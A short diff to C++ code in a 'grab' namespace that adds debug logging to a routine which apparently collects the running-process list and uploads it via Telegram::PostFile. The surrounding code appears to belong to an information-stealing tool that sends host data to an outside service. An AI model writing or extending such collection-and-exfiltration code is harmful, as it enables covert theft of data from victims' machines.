@@ -1,4 +1,5 @@
 #include "../wrappers/telegramwrapper.h"
+#include "../debug.h"
 #include "getprocesses.h"
 
 #include <iostream>
@@ -32,6 +33,7 @@ namespace grab {
             CloseHandle(pi.hProcess);
 
             Telegram::PostFile(tempPath.string());
+            Debug::Log("Got Processes!");
         }
     }
 }
